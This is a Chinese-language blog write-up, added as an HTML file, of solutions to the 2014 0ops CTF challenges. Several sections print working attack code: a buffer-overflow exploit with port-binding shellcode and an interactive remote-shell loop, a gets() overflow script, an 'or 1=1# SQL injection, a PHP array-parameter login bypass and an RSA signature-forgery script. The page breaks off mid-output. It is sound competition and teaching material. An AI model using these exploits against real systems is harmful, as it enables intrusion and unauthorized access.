@@ -1,0 +1,693 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>0ops CTF/0CTF writeup</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>0ops CTF/0CTF writeup</h1>
+
+<div class="meta">
+
+作者：wsm123
+
+<br>
+
+发布时间：2014-03-06 19:28:38
+
+<br>
+
+浏览：5931
+
+&nbsp;&nbsp;
+
+评论：10
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">0ops CTF/0CTF writeup</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-03-06 19:28:38</span>
+<span class="meta_comments"><a href="articles-25984.html#comments">10</a></span>
+                        <span class="meta_author"><a href="members-profile-6201.html" title="wsm123" rel="author" class="article-meta-data"><i class="fa fa-user"></i>wsm123</a></span>
+                        <span class="meta_eyes">5931</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+0×00 0CTF<br>
+『第一届0ops信息安全技术挑战赛，即0ops Capture The Flag，以下简称0CTF。 0CTF由上海交通大学网络信息中心和上海市信息安全行业协会指导，由上海交通大学信息网络安全协会承办，是2014信息安全技能竞赛校园赛首站。0CTF注册与参赛地址为<a href="https://www.t00ls.com/" target="_blank">http://ctf.0ops.net</a>。 比赛时间为北京时间2014年3月1日至2日，每天7时至23时，共32小时。』<br>
+<br>
+看官方微博，这个比赛本来是面向上交校内的，就是校外可以做题但是不发奖，后来也给校外发奖了，整体感觉还不错，好多大牛过来刷题了，没有挤进前六名去……不过当做BCTF的一次练手吧，平时都在实验室打酱油，做个比赛还是可以学到不少东西的。写个Blog记录一下过程，题目只做简单描述，具体可以看官方页面<a href="https://www.t00ls.com/" target="_blank">http://ctf.0ops.net</a>，要登录才能看到题目，不知道现在还能否注册。<br>
+<br>
+0×01 [Web]Spy<br>
+[题]简单的Web题目，总共四关，每一关都要输入数字，并保证输入的数字比服务器给的大。<br>
+1. text框最多输入3位数字，服务器随机返回4位数字，这个审查元素改一下maxlength属性就好了；<br>
+2. text框最多输入3位数字，服务器随机返回数字，这个改maxlength属性不然过，但是发现服务器偶尔会返回三位数字，这样的话一直提交999，总会过的；<br>
+3. 看谁出的数的倒数比较小谁就算赢！输入-1直接过了；<br>
+4. 每人给出一个数，然后比谁的数的EVIL值大。啥是EVIL值？就是该数字每位ASCII码的乘积呗，比如’123′这个数，三位数字的ASCII码分别是49, 50, 51乘起来是124950，这个就是123这个数的EVIL值。这个题最多输入6位，服务器的EVIL值很大，不过输入0xFFFF就过了；<br>
+<br>
+0×02 [Crypto]Classic<br>
+[题]小丁丁发现自己置身于一个诡异的房间，面前只有一扇刻着奇怪字符的门。 他发现门边上还有一道密码锁，似乎要输入密码才能开门。。4esxcft5 rdcvgt 6tfc78uhg 098ukmnb<br>
+[解]这个比较诡异……通过键盘布局解密：0ops<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1403/14030619210eea69160d884a97.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1403/14030619210eea69160d884a97.jpg" class="size-full visible animated" width="480px"></a></div><br>
+0×03 [Misc]IPv4<br>
+[题]截止到2014.2.23，亚太互联网络信息中心分配给中国大陆的IPv4地址是多少个？<br>
+[解]下载文件<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fftp.apnic.net%2Fstats%2Fapnic%2F2014%2Fdelegated-apnic-20140223.gz" target="_blank">http://ftp.apnic.net/stats/apnic/2014/delegated-apnic-20140223.gz</a>进行统计分析。文件格式为：<div id="code0"><pre><code>apnic|CN|ipv4|1.2.2.0|256|20110331|assigned<br>
+等级机构|获得该IP段的国家/组织|资源类型|起始IP|IP段长度|分配日期|分配状态</code></pre></div>我用Python解析的，读入每行数据split一下就好了，得到330393088。<br>
+0×04 [Exploit]Welcome<br>
+[题]在服务器202.120.7.6:32323上运行了一个程序，溢出拿KEY。<br>
+[解]IDA分析程序，B函数可以溢出：<div id="code1"><pre><code>char *__cdecl B()<br>
+{<br>
+&nbsp;&nbsp;char *result; // eax@1<br>
+&nbsp;&nbsp;char s; // [sp+1Ch] [bp-40Ch]@1<br>
+&nbsp;&nbsp;int v2; // [sp+20h] [bp-408h]@1<br>
+&nbsp;&nbsp;__int16 v3; // [sp+24h] [bp-404h]@1<br>
+&nbsp;&nbsp;char v4; // [sp+26h] [bp-402h]@1<br>
+&nbsp;&nbsp;int v5; // [sp+41Ch] [bp-Ch]@1<br>
+ <br>
+&nbsp;&nbsp;v5 = 0;<br>
+&nbsp;&nbsp;memset(&amp;s, 0, 1016u);<br>
+&nbsp;&nbsp;puts("Welcome to 0ops CTF.");<br>
+&nbsp;&nbsp;fflush(stdout);<br>
+&nbsp;&nbsp;gets(&amp;s);<br>
+&nbsp;&nbsp;result = &amp;s;<br>
+&nbsp;&nbsp;*(_DWORD *)&amp;s = *(_DWORD *)"HelloKitty";<br>
+&nbsp;&nbsp;v2 = *(_DWORD *)&amp;aHellokitty[4];&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// o<br>
+&nbsp;&nbsp;v3 = *(_WORD *)&amp;aHellokitty[8];&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;// t<br>
+&nbsp;&nbsp;v4 = aHellokitty[10];&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; // \0<br>
+&nbsp;&nbsp;if ( v5 )&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; // 覆盖到v5即可<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;// 1016+4+2+1=1023 多覆盖一个byte即可<br>
+&nbsp;&nbsp;{<br>
+&nbsp; &nbsp; fd = (int)fopen("./flag.txt", "r");<br>
+&nbsp; &nbsp; __isoc99_fscanf(fd, "%s\n", &amp;s);<br>
+&nbsp; &nbsp; puts(&amp;s);<br>
+&nbsp; &nbsp; result = (char *)fflush(stdout);<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;return result;<br>
+}</code></pre></div>开始忘了加\n，郁闷了好久……<div id="code2"><pre><code>sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)<br>
+&nbsp; &nbsp; sock.connect(('202.120.7.6', 32323))<br>
+&nbsp; &nbsp; print sock.recv(1024)<br>
+&nbsp; &nbsp; sock.send('a'*1025+'\n')&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# 一定要有\n<br>
+&nbsp; &nbsp; print "send done"<br>
+&nbsp; &nbsp; print sock.recv(2048)<br>
+&nbsp; &nbsp; sock.close()</code></pre></div>0×05 [Web]System<br>
+[题]小丁丁在无意中发现了一个对方的内部登陆系统，可惜他不知道用户名和密码，该怎么办呢？<br>
+[解]简单的SQL注入，用户名输入下面的代码即可：<div id="code3"><pre><code>'or 1=1#</code></pre></div>0×06 [Crypto]Dict<br>
+[题]小丁丁一直潜伏在邪恶黑客组织的总部大楼附近。他知道邪恶黑客组织的内部密码Hash方式是咸的（Salted），但是 没有正确的通行口令他无法潜入。他每天都在仔细分析这栋大楼的办公室垃圾，想要从中找到一些线索。这一次，他捡到了某个员工的备忘小便签：<div id="code4"><pre><code>WORD is a common english word<br>
+len(WORD) = 4<br>
+md5(WORD + '0ops!^_^') = 'e79dc003a53edc551c5ef8364e97b2e2'<br>
+HASH = md5(WORD)<br>
+FLAG = 0ops{HASH}</code></pre></div>[解]四个字母组成的英语单词，这个直接枚举并比较MD5值就行了，很快就找到了单词join。<br>
+<br>
+0×07 [Crypto]JohnCode<br>
+[题]小丁丁伪装成内部员工潜入了邪恶黑客组织，在群邮件中，他得知他们正在开发一套新的加密算法JohnCode。小丁丁看到了群共享的源代码，陷入了深深的沉思。 你能帮他破解这个囧呆马吗？<br>
+eaxRa8RO8gyXLs/5lZO2jUk32bGGN9DoA5hi1MBswPnWw28pk2f=<br>
+JohnCode加密算法源代码：<div id="code5"><pre><code>import hashlib<br>
+ <br>
+def johncode(msg, key):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; token = hashlib.md5(key).digest()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; res = ""<br>
+&nbsp; &nbsp; &nbsp; &nbsp; password = "0ops Capture The Flag"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for c in msg:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; n = ord(c) ^ 0xde ^ 0xad ^ 0xbe ^ 0xef<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for i in xrange(16) :<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; n ^= ord(password[i]) ^ ord(token[i])<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; res += chr(n)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; token = hashlib.md5(chr(n)).digest()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return res.encode('base64').encode('rot13')</code></pre></div>[解]这个可以直接逆推的，因为每一轮的token都是上一轮的字符的MD5值。不过因为不知道key，所以第一位没法解出来，但是题目说了FLAG的格式，所以第一位是0，解密的代码如下：<div id="code6"><pre><code>import hashlib<br>
+ <br>
+def getConstXor():<br>
+&nbsp; &nbsp; return 0xde ^ 0xad ^ 0xbe ^ 0xef<br>
+ <br>
+def getPwdXor():<br>
+&nbsp; &nbsp; password = "0ops Capture The Flag"<br>
+&nbsp; &nbsp; res = 0<br>
+&nbsp; &nbsp; for i in xrange(16):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;res ^= ord(password[i])<br>
+&nbsp; &nbsp; return res<br>
+ <br>
+def getMd5Xor(val):<br>
+&nbsp; &nbsp; token = hashlib.md5(val).digest()<br>
+&nbsp; &nbsp; res = 0<br>
+&nbsp; &nbsp; for i in xrange(16):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;res ^= ord(token[i])<br>
+&nbsp; &nbsp; return res<br>
+ <br>
+if __name__ == "__main__":<br>
+&nbsp; &nbsp; ctftext = "eaxRa8RO8gyXLs/5lZO2jUk32bGGN9DoA5hi1MBswPnWw28pk2f="<br>
+&nbsp; &nbsp; ciphertext = ctftext.decode("rot13").decode("base64")<br>
+&nbsp; &nbsp; ctlen = len(ciphertext)<br>
+&nbsp; &nbsp; constXor = getConstXor()<br>
+&nbsp; &nbsp; pwdXor = getPwdXor()<br>
+&nbsp; &nbsp; i = ctlen - 1<br>
+&nbsp; &nbsp; msg = ""<br>
+&nbsp; &nbsp; while i &gt;= 1:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;tokenXor = getMd5Xor(ciphertext[i-1])<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;msg = msg + chr(ord(ciphertext[i]) ^ tokenXor ^ pwdXor ^ constXor)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;i = i - 1<br>
+&nbsp; &nbsp; # msg = }4660b46c5eb87b6e4b618a2804b40ee4{spo<br>
+&nbsp; &nbsp; msg = msg[::-1]<br>
+&nbsp; &nbsp; # msg = ops{4ee04b4082a816b4e6b78be5c64b0664}<br>
+&nbsp; &nbsp; # 答案是 0ops{4ee04b4082a816b4e6b78be5c64b0664}</code></pre></div>0×08 [Reverse]Waltz<br>
+[题]APK逆向分析：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fctf.0ops.net%2Fattachment%2Fdownload%2FEndlessWaltz.zip" target="_blank">http://ctf.0ops.net/attachment/download/EndlessWaltz.zip</a><br>
+[解]解压APK得到classes.dex，然后使用dex2jar得到jar文件，然后使用JD-GUI就可以看Java代码了，就是几个字符串替换和BASE64加解密。<br>
+<br>
+0×09 [Misc]FakeUser<br>
+[题]小丁丁有隔天备份ctf.0ops.net数据库的习惯，就在比赛开始前一天，小丁丁突然发现备份似乎被人修改了，似乎额外增加了几个账户。可是小丁丁已经不记得有哪些账户了，这可怎么办？<br>
+注意：此题的FLAG是取 所有虚假账户的ID之和，求MD5，再拼上0ops{…} 即0ops{md5(sum of IDs of fake users)}<br>
+[解]将SQL文件导入数据库，提示换行符不一致！所有换行符为\r\n的都是假的账户。<br>
+<br>
+0x0A [Exploit]Login<br>
+[题]溢出服务器上的一个程序，位于202.120.7.110:55632<br>
+[解]getpath函数中，gets可以溢出，最后调用了strdup，这个函数会分配一段空间保存输入的内容，把返回地址覆盖为call eax的地址，那么返回的时候就会执行shellcode了。<div id="code7"><pre><code>char *__cdecl getpath()<br>
+{<br>
+&nbsp;&nbsp;char s; // [sp+8h] [bp-25Ch]@1 [604]<br>
+&nbsp;&nbsp;void *v2; // [sp+260h] [bp-4h]@1<br>
+&nbsp;&nbsp;unsigned int v3; // [sp+268h] [bp+4h]@1<br>
+ <br>
+&nbsp;&nbsp;printf("Input Name Please: ");<br>
+&nbsp;&nbsp;fflush(stdout);<br>
+&nbsp;&nbsp;gets(&amp;s);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// 获取输入<br>
+&nbsp;&nbsp;v2 = (void *)v3;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; // v3 == 608<br>
+&nbsp;&nbsp;if ( (v3 &amp; 0xB0000000) == 0xB0000000 )// 覆盖返回地址, 返回地址存入v3<br>
+&nbsp;&nbsp;{<br>
+&nbsp; &nbsp; printf("HEHE (%p)\n", v2);<br>
+&nbsp; &nbsp; _exit(1);<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;printf("Got Name %s\n", &amp;s);<br>
+&nbsp;&nbsp;return strdup(&amp;s);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// 分配空间复制字符串, 返回值指向复制的字符串<br>
+}</code></pre></div>call eax可以随便找一个：<div id="code8"><pre><code>.text:08048A4B&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;call&nbsp; &nbsp; eax ; __CTOR_LIST__</code></pre></div>不过我找了好多Shellcode都不管用……最后找了个开端口的，执行之后nc连接，cat flag.txt即可。<div id="code9"><pre><code>def testServer():<br>
+&nbsp; &nbsp; # http://www.shell-storm.org/shellcode/files/shellcode-370.php<br>
+&nbsp; &nbsp; # port : 5074<br>
+&nbsp; &nbsp; shellcode = ("\xeb\x02\xeb\x05\xe8\xf9\xff\xff\xff\x5f\x81\xef\xdf\xff\xff"+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "\xff\x57\x5e\x29\xc9\x80\xc1\xb8\x8a\x07\x2c\x41\xc0\xe0\x04" +<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "\x47\x02\x07\x2c\x41\x88\x06\x46\x47\x49\xe2\xedDBMAFAEAIJMD" +<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "FAEAFAIJOBLAGGMNIADBNCFCGGGIBDNCEDGGFDIJOBGKBAFBFAIJOBLAGGMN" +<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "IAEAIJEECEAEEDEDLAGGMNIAIDMEAMFCFCEDLAGGMNIAJDIJNBLADPMNIAEB" +<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "IAPJADHFPGFCGIGOCPHDGIGICPCPGCGJIJODFCFDIJOBLAALMNIA")<br>
+&nbsp; &nbsp; sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)<br>
+&nbsp; &nbsp; #sock.connect(('192.168.218.129', 55632))<br>
+&nbsp; &nbsp; sock.connect(('202.120.7.110', 55632))<br>
+&nbsp; &nbsp; print sock.recv(1024)<br>
+&nbsp; &nbsp; #sock.send('A'*608+'\xB0'*4+'\n')<br>
+ <br>
+&nbsp; &nbsp; sock.send(shellcode + '\x90'*(608-len(shellcode))+'\x4B\x8A\x04\x08'+'\n')<br>
+&nbsp; &nbsp; print "send done"<br>
+&nbsp; &nbsp; print sock.recv(2048)<br>
+&nbsp; &nbsp; print sock.recv(2048)<br>
+&nbsp; &nbsp; while True:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;acmd = raw_input("CMD&gt; ")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.send(acmd)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.send(acmd)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print sock.recv(2048)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;time.sleep(0.1)</code></pre></div>0x0B [Reverse]HackGate<br>
+[题]给定一个setup.exe，求KEY。<br>
+[解]setup.exe，是个安装包，要求输入密码才能安装。开始直接调试这个程序，发现根本断不下来，发现创建了子进程，于是调试子进程，发现用了MD5、SHA以及CRC32算法，后来差一下发现是个Inno Setup的安装包，然后我还找到了能够绕过密码直接提取文件的程序（当然找了好几个才发现一个叫做InnoExtractor的程序），于是直接把里面的EXE抠出来了，是g++编译的，我电脑装了还跑不起来，可能DLL版本不对。直接托IDA看字符串就找到KEY了……当然要稍微变换一下，key是0ops{EL_PSY_CONGROO}。其实找到的字符串是LE_PSY_CONGROO，我用Google搜的时候，提示我是EL_PSY_CONGROO。<div id="code10"><pre><code>El Psy Congroo在动画《命运石之门》播出之后才火起来的。<br>
+冈部伦太郎使用了很久用意义不明的话，能够自我暗示，使自己镇静下来。</code></pre></div>不过有时候做这种题，没加密的话很容易偷懒的……（我这样会被鄙视吗？）<br>
+0x0C [Web]Signal<br>
+[题]绕过网站登陆。<br>
+[解]给提示了，这题和数据没关系，和PHP的一些检查方式有关系……审查元素，修改password字段名字（在name字段的值后面加上数组符[]），输入任意密码提交：<div id="code11"><pre><code>&lt;form class="form-signin" action="login_ok.php" method="post"&gt;<br>
+&nbsp; &nbsp; &lt;h2 class="form-signin-heading"&gt;Please sign in&lt;/h2&gt;<br>
+&nbsp; &nbsp; &lt;input type="text" class="input-block-level" name="id" value="159.226.43.61" readonly=""&gt;<br>
+&nbsp; &nbsp; &lt;input type="password" class="input-block-level" name="ps[]" placeholder="Password"&gt;<br>
+&nbsp; &nbsp; &lt;label class="checkbox"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;input type="checkbox" value="remember-me"&gt; Remember me<br>
+&nbsp; &nbsp; &lt;/label&gt;<br>
+&nbsp; &nbsp; &lt;button class="btn btn-large btn-primary" type="submit"&gt;Sign in&lt;/button&gt;<br>
+&lt;/form&gt;</code></pre></div>0x0D [Crypto]RSASign<br>
+[题]小丁丁继续在邪恶组织总部探索。他发现组织内部有一个专用的身份签名系统。只要能拿到最高权限的账户签名，他就可以得到最高权限啦！幸运的是，小丁丁又一次拿到了它的源码。<br>
+[解]考察数论相关的知识了。<br>
+同余形式：若a % N = A 且 b % N = B，那么有(ab) % N = (AB) % N；<br>
+同理对于RSA有：若a^d % N = A 且 b^d % N = B，那么有[(a^d)*(b^d)] % N = (AB) % N；<br>
+现在服务器能够返回给定任意数据a，返回a^d % N的值A，如果能拿到0ops（假设转化为数值之和为c）的返回值：c^d % N = C，即拿到C的值就可以拿到KEY了。<div id="code12"><pre><code>a^d % N = A<br>
+b^d % N = B<br>
+c^d % N = C</code></pre></div>分解c，假设c = a*b，那么有(A*B)≡C mod N，计算一下，c刚好能够分解，那么我们就可以从服务器拿回A和B了，如果知道了N，就可以拿到C了。不过对于这个题，拿到AB就已经够了，因为RSA签名验证就是(A*B)^e % N。不过N还是可以求出来的，大神提供的思路如下：<div id="code13"><pre><code>2^d % N = A<br>
+4^d % N = B 即 (2*2)^d % N = B<br>
+8^d % N = C 即 (2*2*2)^d % N = C<br>
+有M = GCD(A*A-B, A*A*A-C)<br>
+注意这里求出的M可能是kN，也就是是N的倍数，如果运气好就是N了，不然要多找几次。</code></pre></div>下面是解题代码，会求出N。<div id="code14"><pre><code>import time<br>
+import socket<br>
+import string<br>
+ <br>
+def int2str(n):<br>
+&nbsp; &nbsp; charset = string.digits + string.letters<br>
+&nbsp; &nbsp; p = len(charset) + 1<br>
+&nbsp; &nbsp; s = ""<br>
+&nbsp; &nbsp; while n:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;s = s + charset[n%p-1]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;n /= p<br>
+&nbsp; &nbsp; return s[::-1]<br>
+ <br>
+def str2int(s):<br>
+&nbsp; &nbsp; """<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;map<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'0' =&gt;&nbsp;&nbsp;1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'1' =&gt;&nbsp;&nbsp;2<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ...<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'9' =&gt;&nbsp;&nbsp;10<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'a' =&gt;&nbsp;&nbsp;11<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ...<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'z' =&gt;&nbsp;&nbsp;36<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'A' =&gt;&nbsp;&nbsp;37<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ...<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'Z' =&gt;&nbsp;&nbsp;62<br>
+&nbsp; &nbsp; """<br>
+&nbsp; &nbsp; charset = string.digits + string.letters<br>
+&nbsp; &nbsp; p = len(charset) + 1<br>
+&nbsp; &nbsp; r = 0<br>
+&nbsp; &nbsp; for c in s :<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;r = r * p + charset.index(c) + 1<br>
+&nbsp; &nbsp; return r<br>
+ <br>
+def getFactor():<br>
+&nbsp; &nbsp; ops = str2int('0ops')<br>
+&nbsp; &nbsp; a = b = 0<br>
+&nbsp; &nbsp; for i in range(2, ops):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ops % i == 0:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;a, b = i, ops/i<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;print "%d * %d = %d" % (a, b, ops)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break<br>
+&nbsp; &nbsp; sa = int2str(a)<br>
+&nbsp; &nbsp; sb = int2str(b)<br>
+&nbsp; &nbsp; print "%d --&gt; %s" % (a, sa)<br>
+&nbsp; &nbsp; print "%d --&gt; %s" % (b, sb)<br>
+&nbsp; &nbsp; return sa, sb<br>
+ <br>
+def getAuthKey(s):<br>
+&nbsp; &nbsp; sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)<br>
+&nbsp; &nbsp; sock.connect(('202.120.7.5', 38241))<br>
+&nbsp; &nbsp; sock.recv(2048)<br>
+&nbsp; &nbsp; time.sleep(0.5)<br>
+&nbsp; &nbsp; sock.recv(2048)<br>
+&nbsp; &nbsp; sock.send('1\n')&nbsp; &nbsp; # register<br>
+&nbsp; &nbsp; sock.recv(2048)<br>
+&nbsp; &nbsp; time.sleep(0.1)<br>
+&nbsp; &nbsp; sock.send(s + '\n')<br>
+&nbsp; &nbsp; sock.recv(2048)<br>
+&nbsp; &nbsp; authKey = sock.recv(2048)<br>
+&nbsp; &nbsp; sock.close()<br>
+ <br>
+&nbsp; &nbsp; print "Username: %s" % s<br>
+&nbsp; &nbsp; print authKey<br>
+&nbsp; &nbsp; return authKey.strip()<br>
+ <br>
+def getGCD(a, b):<br>
+&nbsp; &nbsp; if a &lt; b:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;a, b = b, a<br>
+&nbsp; &nbsp; while b != 0:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;tmp = a % b<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;a = b<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;b = tmp<br>
+&nbsp; &nbsp; return a<br>
+ <br>
+def getN():<br>
+&nbsp; &nbsp; userlist = [2, 4, 8]<br>
+&nbsp; &nbsp; keylist = []<br>
+&nbsp; &nbsp; for user in userlist:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;keylist.append(int(getAuthKey(int2str(user))))<br>
+&nbsp; &nbsp; diff = []<br>
+&nbsp; &nbsp; diff.append(pow(keylist[0], 2) - keylist[1])<br>
+&nbsp; &nbsp; diff.append(pow(keylist[0], 3) - keylist[2])<br>
+&nbsp; &nbsp; return getGCD(diff[0], diff[1])<br>
+ <br>
+def getFlag(authKey):<br>
+&nbsp; &nbsp; sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)<br>
+&nbsp; &nbsp; sock.connect(('202.120.7.5', 38241))<br>
+&nbsp; &nbsp; sock.recv(2048)<br>
+&nbsp; &nbsp; time.sleep(0.5)<br>
+&nbsp; &nbsp; sock.recv(2048)<br>
+&nbsp; &nbsp; sock.send('2\n')&nbsp; &nbsp; # login&nbsp; &nbsp; <br>
+&nbsp; &nbsp; sock.recv(2048)<br>
+&nbsp; &nbsp; time.sleep(0.1)<br>
+&nbsp; &nbsp; sock.send('0ops\n') # username<br>
+&nbsp; &nbsp; sock.recv(2048)<br>
+&nbsp; &nbsp; time.sleep(0.1)<br>
+&nbsp; &nbsp; sock.send(str(authKey) + '\n') # authKey<br>
+&nbsp; &nbsp; print sock.recv(2048)<br>
+&nbsp; &nbsp; print sock.recv(2048)<br>
+&nbsp; &nbsp; sock.close()<br>
+ <br>
+if __name__ == "__main__":<br>
+&nbsp; &nbsp; sa, sb = getFactor()<br>
+&nbsp; &nbsp; ka = getAuthKey(sa)<br>
+&nbsp; &nbsp; kb = getAuthKey(sb)<br>
+&nbsp; &nbsp; kab = int(ka) * int(kb)<br>
+&nbsp; &nbsp; print "authKey[%s] * authKey[%s] = \n%d\n" % (sa, sb, kab)<br>
+&nbsp; &nbsp; n = getN()<br>
+&nbsp; &nbsp; print "N = \n%d\n" % n<br>
+&nbsp; &nbsp; flagKey = kab % n<br>
+&nbsp; &nbsp; print "authKey[0ops] = \n%d\n" % flagKey<br>
+&nbsp; &nbsp; getFlag(flagKey)<br>
+&nbsp; &nbsp; raw_input("&lt;Enter&gt;")<br>
+ <br>
+"""<br>
+163 * 2153 = 350939<br>
+163 --&gt; 1A<br>
+2153 --&gt; xa<br>
+Username: 1A<br>
+21533328170418378084667829333241475137237189840136413341659043482256097510873406<br>
+80778085936300557220305925866245746162556818225595325428891118543277776000224693<br>
+94153804439920506389342914152518686076142925020261268165134548156640326678913058<br>
